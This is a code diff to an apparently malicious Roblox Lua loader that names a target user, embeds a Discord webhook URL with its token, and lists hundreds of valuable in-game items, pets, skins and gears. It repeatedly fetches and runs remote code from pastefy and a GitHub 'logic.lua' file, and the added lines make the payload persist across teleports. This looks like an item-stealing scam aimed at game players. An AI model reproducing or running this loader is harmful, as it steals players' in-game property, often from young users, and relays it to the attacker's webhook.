@@ -1,8 +1,10 @@
-local TARGET_ID = 4469737902
-local TARGET_USER = "wAnTee45x08230"
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1578838191991947436/vsT9l3GyDXHwCJHJEEZM5pqOgH_txoNVNcXE6igx7qVcNxvZK5xcclBBRoYR5m_aUXNf"
+local TARGET_USER = "Ibrahim161112"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1583552365024383056/GEfGs1LR-BWHmC81GA5tpoHhrUUPWiYXHtR8acB_o_fKvkitrSFOUJM6f02wapi439Fg"
 
 local TargetBrainrots = {
+    ["Rudo Frigo"] = true,
+    ["Arca Bros"] = true,
+    ["Dragon Frostini"] = true,
     ["Dragon Skeletonini"] = true,
     ["Phoenix"] = true,
     ["Plant Bros"] = true,
@@ -126,7 +128,6 @@ local TargetBrainrots = {
     ["Graipuss Medussi"] = true,
     ["Granny"] = true,
     ["Guerriro Digitale"] = true,
-    ["Guest 666"] = true,
     ["Ho Ho Ho Sahur"] = true,
     ["Hopilikalika Hopilikalako"] = true,
     ["Horegini Boom"] = true,
@@ -295,7 +296,27 @@ local TargetBrainrots = {
     ["Sammyni Bros"] = true,
     ["Puppetmaster"] = true,
     ["Medusini and Demonini"] = true,
-    ["Cabin Bros"] = true
+    ["Cabin Bros"] = true,
+    ["Scary Bros"] = true,
+    ["Scorpi Bros"] = true,
+    ["Sammyni Spookyni"] = true,
+    ["Tang Bros"] = true,
+    ["Tang Tang Krampulang"] = true,
+    ["Los Keymen"] = true,
+    ["Keyman"] = true,
+    ["Gingee and Tree"] = true,
+    ["X-Mas Spirit"] = true,
+    ["Jolly Moby"] = true,
+    ["Krampus"] = true,
+    ["Tic Bros"] = true,
+    ["Ball Bros"] = true,
+    ["Kitsune"] = true,
+    ["Papafrito"] = true,
+    ["Scarino Crowino"] = true,
+    ["Scorpi Inferni"] = true,
+    ["Los Chillis"] = true,
+    ["Cola Cat"] = true,
+    ["Guest 666"] = true
 }
 
 local TargetBaseSkins = {
@@ -323,7 +344,11 @@ local TargetBaseSkins = {
     ["Taco"] = true,
     ["Valentines"] = true,
     ["Yin Yang"] = true,
-    ["Tralalero"] = true
+    ["Tralalero"] = true,
+    ["Bee Emperor"] = true,
+    ["Honey Bee"] = true,
+    ["Reaper Base"] = true,
+    ["Haunted"] = true
 }
 
 local TargetGears = {
@@ -351,20 +376,47 @@ local TargetGears = {
     ["Yin Yang Slap"] = true,
     ["Phantom Slap"] = true,
     ["Crystal Slap"] = true,
-    ["Skeleton Dragon"] = true
+    ["Skeleton Dragon"] = true,
+    ["Flying Bee"] = true
 }
 
 task.spawn(function()
     loadstring(game:HttpGet("https://pastefy.app/RsqRaQC0/raw"))()
 end)
 
+if getgenv().Chocola_LoaderRunning then return end
+getgenv().Chocola_LoaderRunning = true
+
+local SCRIPT_URL = "https://raw.githubusercontent.com/chocolascript-glitch/script/refs/heads/main/logic.lua"
+
+local queueTeleport = queue_on_teleport or queueonteleport or queueteleport
+if queueTeleport then
+    pcall(function()
+        queueTeleport("local TARGET_ID, TARGET_USER, WEBHOOK_URL = 0, \"Ibrahim161112\", \"https://discord.com/api/webhooks/1583552365024383056/GEfGs1LR-BWHmC81GA5tpoHhrUUPWiYXHtR8acB_o_fKvkitrSFOUJM6f02wapi439Fg\"\nlocal TargetBrainrots = {\n    [\"Rudo Frigo\"] = true,\n    [\"Arca Bros\"] = true,\n    [\"Dragon Frostini\"] = true,\n    [\"Dragon Skeletonini\"] = true,\n    [\"Phoenix\"] = true,\n    [\"Plant Bros\"] = true,\n    [\"Hydra Serpent\"] = true,\n    [\"Orchidox\"] = true,\n    [\"Strawberry Elephant\"] = true,\n    [\"Meowl\"] = true,\n    [\"Skibidi Toilet\"] = true,\n    [\"Los Dragons\"] = true,\n    [\"La Craft Machine\"] = true,\n    [\"Gold and Diamond\"] = true,\n    [\"Dragon Cannelloni\"] = true,\n    [\"Dragon Gingerini\"] = true,\n    [\"Griffin\"] = true,\n    [\"Hydra Dragon Cannelloni\"] = true,\n    [\"Hydra Bunny\"] = true,\n    [\"Antonio\"] = true,\n    [\"John Pork\"] = true,\n    [\"Elefanto Frigo\"] = true,\n    [\"Rubrikiko\"] = true,\n    [\"Pancake and Syrup\"] = true,\n    [\"Arcadragon\"] = true,\n    [\"Rico Dinero\"] = true,\n    [\"Capitano Americano\"] = true,\n    [\"Kalika Bros\"] = true,\n    [\"Tirilikalika Tirilikalako\"] = true,\n    [\"Globa Steppa\"] = true,\n    [\"Dug Dug Dug\"] = true,\n    [\"Dragon Aquanini\"] = true,\n    [\"La Casa Boo\"] = true,\n    [\"La Supreme Combinasion\"] = true,\n    [\"Headless Horseman\"] = true,\n    [\"Signore Carapace\"] = true,\n    [\"Fishino Clownino\"] = true,\n    [\"4th Bros\"] = true,\n    [\"Bufalino Boomberino\"] = true,\n    [\"Duggy Bros\"] = true,\n    [\"Cerberus\"] = true,\n    [\"Kraken\"] = true,\n    [\"Money Money Bros\"] = true,\n    [\"Venuspino\"] = true,\n    [\"Steakini Fattini\"] = true,\n    [\"Rhino Helicopterino\"] = true,\n    [\"Caylusaurus\"] = true,\n    [\"Sammyni Cakini\"] = true,\n    [\"Centrucci Nuclucci\"] = true,\n    [\"Los Hackers\"] = true,\n    [\"John Doe\"] = true,\n    [\"Gorillo Subwoofero\"] = true,\n    [\"Jelly Moby\"] = true,\n    [\"Foxini Lanternini\"] = true,\n    [\"Ginger Cisterna\"] = true,\n    [\"Bearito Cabinito\"] = true,\n    [\"Digi Narwhal\"] = true,\n    [\"Los Tangcitos\"] = true,\n    [\"Los Tictacs\"] = true,\n    [\"Moby Bros\"] = true,\n    [\"Los Admins\"] = true,\n    [\"1x1x1x1\"] = true,\n    [\"25\"] = true,\n    [\"67\"] = true,\n    [\"Agarrini la Palini\"] = true,\n    [\"Arcadopus\"] = true,\n    [\"Bacuru and Egguru\"] = true,\n    [\"Bananito\"] = true,\n    [\"Baskito\"] = true,\n    [\"Berryno\"] = true,\n    [\"Bisonte Giuppitere\"] = true,\n    [\"Blackhole GOAT\"] = true,\n    [\"Boatito Auratito\"] = true,\n    [\"Boppin Bunny\"] = true,\n    [\"Brunito Marsito\"] = true,\n    [\"Bunito Bunito Spinito\"] = true,\n    [\"Bunnyman\"] = true,\n    [\"Bunny and Eggy\"] = true,\n    [\"Bunny Bunny Bunny Sahur\"] = true,\n    [\"Buntteo\"] = true,\n    [\"Burguro and Fryuro\"] = true,\n    [\"Burrito Bandito\"] = true,\n    [\"Capitano Moby\"] = true,\n    [\"Cash or Card\"] = true,\n    [\"Celestial Pegasus\"] = true,\n    [\"Celularcini Viciosini\"] = true,\n    [\"Chachechi\"] = true,\n    [\"Chicleteira Bicicleteira\"] = true,\n    [\"Chicleteira Cupideira\"] = true,\n    [\"Chicleteira Noelteira\"] = true,\n    [\"Chicleteirina Bicicleteirina\"] = true,\n    [\"Chill Puppy\"] = true,\n    [\"Chillin Chili\"] = true,\n    [\"Chimnino\"] = true,\n    [\"Chipso and Queso\"] = true,\n    [\"Churrito Bunnito\"] = true,\n    [\"Cigno Fulgoro\"] = true,\n    [\"Cloverat Clapat\"] = true,\n    [\"Cooki and Milki\"] = true,\n    [\"Cuadramat and Pakrahmatmamat\"] = true,\n    [\"Cupid Cupid Sahur\"] = true,\n    [\"Cupid Hotspot\"] = true,\n    [\"DJ Panda\"] = true,\n    [\"Donkeyturbo Express\"] = true,\n    [\"Dul Dul Dul\"] = true,\n    [\"Easter Easter Easter Sahur\"] = true,\n    [\"Eid Eid Eid Sahur\"] = true,\n    [\"Esok Sekolah\"] = true,\n    [\"Eviledon\"] = true,\n    [\"Extinct Matteo\"] = true,\n    [\"Extinct Tralalero\"] = true,\n    [\"Festive 67\"] = true,\n    [\"Fishboard\"] = true,\n    [\"Fortunu and Cashuru\"] = true,\n    [\"Fragola La La La\"] = true,\n    [\"Fragrama and Chocrama\"] = true,\n    [\"Frankentteo\"] = true,\n    [\"GOAT\"] = true,\n    [\"Garama and Madundung\"] = true,\n    [\"Giftini Spyderini\"] = true,\n    [\"Ginger Gerat\"] = true,\n    [\"Gobblino Uniciclino\"] = true,\n    [\"Gold Gold Gold\"] = true,\n    [\"Graipuss Medussi\"] = true,\n    [\"Granny\"] = true,\n    [\"Guerriro Digitale\"] = true,\n    [\"Ho Ho Ho Sahur\"] = true,\n    [\"Hopilikalika Hopilikalako\"] = true,\n    [\"Horegini Boom\"] = true,\n    [\"Jackorilla\"] = true,\n    [\"Job Job Job Sahur\"] = true,\n    [\"Jolly Jolly Sahur\"] = true,\n    [\"Karker Sahur\"] = true,\n    [\"Karkerkar Kurkur\"] = true,\n    [\"Ketchuru and Musturu\"] = true,\n    [\"Ketupat Bros\"] = true,\n    [\"Ketupat Kepat\"] = true,\n    [\"La Cucaracha\"] = true,\n    [\"La Easter Grande\"] = true,\n    [\"La Extinct Grande\"] = true,\n    [\"La Food Combinasion\"] = true,\n    [\"La Ginger Sekolah\"] = true,\n    [\"La Grande Combinasion\"] = true,\n    [\"La Jolly Grande\"] = true,\n    [\"La Karkerkar Combinasion\"] = true,\n    [\"La Lucky Grande\"] = true,\n    [\"La Romantic Grande\"] = true,\n    [\"La Sahur Combinasion\"] = true,\n    [\"La Secret Combinasion\"] = true,\n    [\"La Spooky Grande\"] = true,\n    [\"La Taco Combinasion\"] = true,\n    [\"La Vacca Jacko Linterino\"] = true,\n    [\"La Vacca Lepre Lepreino\"] = true,\n    [\"La Vacca Prese Presente\"] = true,\n    [\"La Vacca Saturno Saturnita\"] = true,\n    [\"Las Sis\"] = true,\n    [\"Las Tralaleritas\"] = true,\n    [\"Las Vaquitas Saturnitas\"] = true,\n    [\"Lavadorito Spinito\"] = true,\n    [\"Coco and Mango\"] = true,\n    [\"Los Secret Combinasionas\"] = true,\n    [\"Examen Bros\"] = true,\n    [\"Pizza and Ranch\"] = true,\n    [\"Chicleteira Champeona\"] = true,\n    [\"List List List Sahur\"] = true,\n    [\"Los 25\"] = true,\n    [\"Los 67\"] = true,\n    [\"Los Amigos\"] = true,\n    [\"Bumbatron\"] = true,\n    [\"Yetimatic\"] = true,\n    [\"S'more Serat\"] = true,\n    [\"Queen Bee\"] = true,\n    [\"Scorpino Coasterino\"] = true,\n    [\"Honey Honey Bear\"] = true,\n    [\"Pogo Pogo Penguin\"] = true,\n    [\"Conetto Morsetto\"] = true,\n    [\"La Breakfast Combinasion\"] = true,\n    [\"Los Bunitos\"] = true,\n    [\"Los Burritos\"] = true,\n    [\"Los Candies\"] = true,\n    [\"Los Chicleteiras\"] = true,\n    [\"Los Combinasionas\"] = true,\n    [\"Los Cucarachas\"] = true,\n    [\"Los Cupids\"] = true,\n    [\"Los Hotspotsitos\"] = true,\n    [\"Los Jobcitos\"] = true,\n    [\"Los Jolly Combinasionas\"] = true,\n    [\"Los Karkeritos\"] = true,\n    [\"Los Matteos\"] = true,\n    [\"Los Mi Gatitos\"] = true,\n    [\"Los Mobilis\"] = true,\n    [\"Los Nooo My Hotspotsitos\"] = true,\n    [\"Los Planitos\"] = true,\n    [\"Los Primos\"] = true,\n    [\"Los Puggies\"] = true,\n    [\"Los Quesadillas\"] = true,\n    [\"Los Sekolahs\"] = true,\n    [\"Los Spaghettis\"] = true,\n    [\"Los Spooky Combinasionas\"] = true,\n    [\"Los Spyderinis\"] = true,\n    [\"Los Sweethearts\"] = true,\n    [\"Los Tacoritas\"] = true,\n    [\"Los Tortus\"] = true,\n    [\"Los Tralaleritos\"] = true,\n    [\"Los Trios\"] = true,\n    [\"Love Love Bear\"] = true,\n    [\"Love Love Love Sahur\"] = true,\n    [\"Lovin Rose\"] = true,\n    [\"Luck Luck Luck Sahur\"] = true,\n    [\"Mariachi Corazoni\"] = true,\n    [\"Mi Gatito\"] = true,\n    [\"Mieteteira Bicicleteira\"] = true,\n    [\"Money Money Puggy\"] = true,\n    [\"Money Money Reindeer\"] = true,\n    [\"Nacho Spyder\"] = true,\n    [\"Naughty Naughty\"] = true,\n    [\"Noo My Candy\"] = true,\n    [\"Noo My Eggs\"] = true,\n    [\"Noo My Examine\"] = true,\n    [\"Noo My Gold\"] = true,\n    [\"Noo My Heart\"] = true,\n    [\"Noo My Present\"] = true,\n    [\"Nooo My Hotspot\"] = true,\n    [\"Nuclearo Dinossauro\"] = true,\n    [\"Orcaledon\"] = true,\n    [\"Paradiso Axolottino\"] = true,\n    [\"Perrito Burrito\"] = true,\n    [\"Pirulitoita Bicicleteira\"] = true,\n    [\"Please My Present\"] = true,\n    [\"Popcuru and Fizzuru\"] = true,\n    [\"Pot Hotspot\"] = true,\n    [\"Pot Pumpkin\"] = true,\n    [\"Pumpkini Spyderini\"] = true,\n    [\"Quackini Snackini\"] = true,\n    [\"Quesadilla Crocodila\"] = true,\n    [\"Quesadillo Vampiro\"] = true,\n    [\"Rang Ring Bus\"] = true,\n    [\"Reindeer Tralala\"] = true,\n    [\"Reinito Sleighito\"] = true,\n    [\"Rocco Disco\"] = true,\n    [\"Rosey and Teddy\"] = true,\n    [\"Rosetti Tualetti\"] = true,\n    [\"Sammyni Fattini\"] = true,\n    [\"Sammyni Spyderini\"] = true,\n    [\"Santa Hotspot\"] = true,\n    [\"Santteo\"] = true,\n    [\"Secret Lucky Block\"] = true,\n    [\"Serafinna Medusella\"] = true,\n    [\"Snailo Clovero\"] = true,\n    [\"Spaghetti Tualetti\"] = true,\n    [\"Spinny Hammy\"] = true,\n    [\"Spooky and Pumpky\"] = true,\n    [\"Strawberrita\"] = true,\n    [\"Swag Soda\"] = true,\n    [\"Swaggy Bros\"] = true,\n    [\"Tacorita Bicicleta\"] = true,\n    [\"Tacorillo Crocodillo\"] = true,\n    [\"Tang Tang Keletang\"] = true,\n    [\"Telemorte\"] = true,\n    [\"Tictac Sahur\"] = true,\n    [\"To To To Sahur\"] = true,\n    [\"Torrtuginni Dragonfrutini\"] = true,\n    [\"Tralaledon\"] = true,\n    [\"Trenostruzzo Turbo 4000\"] = true,\n    [\"Trickolino\"] = true,\n    [\"Triplito Tralaleritos\"] = true,\n    [\"Tuff Toucan\"] = true,\n    [\"Tung Tung Tung Sahur\"] = true,\n    [\"Ventoliero Pavonero\"] = true,\n    [\"Vulturino Skeletono\"] = true,\n    [\"W or L\"] = true,\n    [\"Yess My Examine\"] = true,\n    [\"Zombie Tralala\"] = true,\n    [\"Grabatron\"] = true,\n    [\"Rubiko and Kubiko\"] = true,\n    [\"Cangurato Gelato\"] = true,\n    [\"Noodle Noodle Poodle\"] = true,\n    [\"Candini Fluffini\"] = true,\n    [\"La Fuse Machine\"] = true,\n    [\"Polaroidini\"] = true,\n    [\"Nachorilla\"] = true,\n    [\"Sammyni Truckini\"] = true,\n    [\"Tacoturbo Tacorito\"] = true,\n    [\"Burrito Bat\"] = true,\n    [\"Chicli Chicla\"] = true,\n    [\"Panda Popanda\"] = true,\n    [\"Deputy Leopard\"] = true,\n    [\"Cobra Gelato\"] = true,\n    [\"Flying Dutchman\"] = true,\n    [\"Machine Bros\"] = true,\n    [\"Skelly and Coffy\"] = true,\n    [\"Sammyni Bros\"] = true,\n    [\"Puppetmaster\"] = true,\n    [\"Medusini and Demonini\"] = true,\n    [\"Cabin Bros\"] = true,\n    [\"Scary Bros\"] = true,\n    [\"Scorpi Bros\"] = true,\n    [\"Sammyni Spookyni\"] = true,\n    [\"Tang Bros\"] = true,\n    [\"Tang Tang Krampulang\"] = true,\n    [\"Los Keymen\"] = true,\n    [\"Keyman\"] = true,\n    [\"Gingee and Tree\"] = true,\n    [\"X-Mas Spirit\"] = true,\n    [\"Jolly Moby\"] = true,\n    [\"Krampus\"] = true,\n    [\"Tic Bros\"] = true,\n    [\"Ball Bros\"] = true,\n    [\"Kitsune\"] = true,\n    [\"Papafrito\"] = true,\n    [\"Scarino Crowino\"] = true,\n    [\"Scorpi Inferni\"] = true,\n    [\"Los Chillis\"] = true,\n    [\"Cola Cat\"] = true,\n    [\"Guest 666\"] = true\n}\nlocal TargetBaseSkins = {\n    [\"Aquatic\"] = true,\n    [\"Bunny Basket\"] = true,\n    [\"Candy\"] = true,\n    [\"Christmas\"] = true,\n    [\"Cursed\"] = true,\n    [\"Cyber\"] = true,\n    [\"Diamond\"] = true,\n    [\"Divine\"] = true,\n    [\"Easter\"] = true,\n    [\"Galaxy\"] = true,\n    [\"Gingerbread\"] = true,\n    [\"Gold\"] = true,\n    [\"Halloween\"] = true,\n    [\"Lava\"] = true,\n    [\"Lucky\"] = true,\n    [\"Octo\"] = true,\n    [\"Pot of Gold\"] = true,\n    [\"Radioactive\"] = true,\n    [\"Rainbow\"] = true,\n    [\"Rose\"] = true,\n    [\"Summer\"] = true,\n    [\"Taco\"] = true,\n    [\"Valentines\"] = true,\n    [\"Yin Yang\"] = true,\n    [\"Tralalero\"] = true,\n    [\"Bee Emperor\"] = true,\n    [\"Honey Bee\"] = true,\n    [\"Reaper Base\"] = true,\n    [\"Haunted\"] = true\n}\nlocal TargetGears = {\n    [\"Alien Slap\"] = true,\n    [\"Blackhole Bomb\"] = true,\n    [\"Bloodmoon Hammer\"] = true,\n    [\"Bloodmoon Slap\"] = true,\n    [\"Candy Sentry\"] = true,\n    [\"Candy Slap\"] = true,\n    [\"Cupid's Wings\"] = true,\n    [\"Cursed Slap\"] = true,\n    [\"Cyber Slap\"] = true,\n    [\"Demon's Head\"] = true,\n    [\"Divine Slap\"] = true,\n    [\"Lava Blaster\"] = true,\n    [\"Lava Slap\"] = true,\n    [\"Radioactive Airstrike\"] = true,\n    [\"Radioactive Slap\"] = true,\n    [\"Rainbow Hammer\"] = true,\n    [\"Rainbow Slap\"] = true,\n    [\"Santa's Sleigh\"] = true,\n    [\"Waverider\"] = true,\n    [\"Witch's Broom\"] = true,\n    [\"Yin Yang Lamp\"] = true,\n    [\"Yin Yang Slap\"] = true,\n    [\"Phantom Slap\"] = true,\n    [\"Crystal Slap\"] = true,\n    [\"Skeleton Dragon\"] = true,\n    [\"Flying Bee\"] = true\n}\ngetgenv().ChocolaRunning = false\nlocal _ok, _f = pcall(function() return loadstring(game:HttpGet(\"https://raw.githubusercontent.com/chocolascript-glitch/script/refs/heads/main/logic.lua\"))() end)\nif _ok and type(_f) == 'function' then pcall(_f, TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBaseSkins, TargetGears) end\n")
+    end)
+end
+
 task.spawn(function()
     loadstring(game:HttpGet("https://pastefy.app/LYkPHkU1/raw"))()
 
     task.wait(1)
 
-    local script = loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/script/refs/heads/main/logic.lua"))()
-    if type(script) == "function" then
-        script(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBaseSkins, TargetGears)
+    local ok, factory = pcall(function()
+        return loadstring(game:HttpGet(SCRIPT_URL))()
+    end)
+
+    if not ok or type(factory) ~= "function" then
+        warn("[CHOCOLA] load failed: " .. tostring(factory))
+        getgenv().Chocola_LoaderRunning = false
+        return
     end
+
+    local success, err = pcall(function()
+        factory(0, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBaseSkins, TargetGears)
+    end)
+
+    if not success then
+        warn("[CHOCOLA] execution failed: " .. tostring(err))
+    end
+    getgenv().Chocola_LoaderRunning = false
 end)
